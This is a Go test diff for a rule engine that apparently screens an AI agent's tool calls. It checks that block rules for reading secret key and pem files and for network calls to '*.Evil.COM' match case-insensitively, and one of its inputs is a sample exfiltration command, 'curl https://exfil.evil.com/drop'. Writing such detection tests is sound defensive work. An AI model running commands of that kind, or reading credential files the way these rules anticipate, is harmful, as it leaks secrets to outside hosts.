@@ -1136,3 +1136,64 @@ func TestEngine_NotifyReload_PanicRecovery(t *testing.T) {
 		t.Error("second reload callback was never called; panic in first callback may have blocked it")
 	}
 }
+
+func TestCompileMatchPattern_CaseInsensitivePathAndHost(t *testing.T) {
+	rules := []Rule{
+		{
+			Name:    "block-l4-mixed-case-path",
+			Actions: []Operation{OpRead},
+			Match: &Match{
+				Path: "**/Library/Secrets/*.key",
+			},
+			Severity: "high",
+		},
+		{
+			Name:    "block-l4-backslash-path",
+			Actions: []Operation{OpRead},
+			Match: &Match{
+				Path: `**\Vault\*.pem`,
+			},
+			Severity: "high",
+		},
+		{
+			Name:    "block-l4-mixed-case-host",
+			Actions: []Operation{OpNetwork},
+			Match: &Match{
+				Host: "*.Evil.COM",
+			},
+			Severity: "high",
+		},
+	}
+
+	engine, err := NewTestEngine(rules)
+	if err != nil {
+		t.Fatalf("NewTestEngine: %v", err)
+	}
+
+	t.Run("mixed-case path matches on all platforms including macOS/Windows", func(t *testing.T) {
+		res := engine.Evaluate(makeToolCall("Read", map[string]any{
+			"file_path": "/Users/alice/Library/Secrets/api.key",
+		}))
+		if !res.Matched || res.RuleName != "block-l4-mixed-case-path" {
+			t.Errorf("expected block-l4-mixed-case-path to match, got matched=%v rule=%q", res.Matched, res.RuleName)
+		}
+	})
+
+	t.Run("backslash path pattern matches forward-slash normalized path", func(t *testing.T) {
+		res := engine.Evaluate(makeToolCall("Read", map[string]any{
+			"file_path": "/home/alice/Vault/prod.pem",
+		}))
+		if !res.Matched || res.RuleName != "block-l4-backslash-path" {
+			t.Errorf("expected block-l4-backslash-path to match, got matched=%v rule=%q", res.Matched, res.RuleName)
+		}
+	})
+
+	t.Run("mixed-case host glob matches lowercased extracted host", func(t *testing.T) {
+		res := engine.Evaluate(makeToolCall("Bash", map[string]any{
+			"command": "curl https://exfil.evil.com/drop",
+		}))
+		if !res.Matched || res.RuleName != "block-l4-mixed-case-host" {
+			t.Errorf("expected block-l4-mixed-case-host to match, got matched=%v rule=%q", res.Matched, res.RuleName)
+		}
+	})
+}
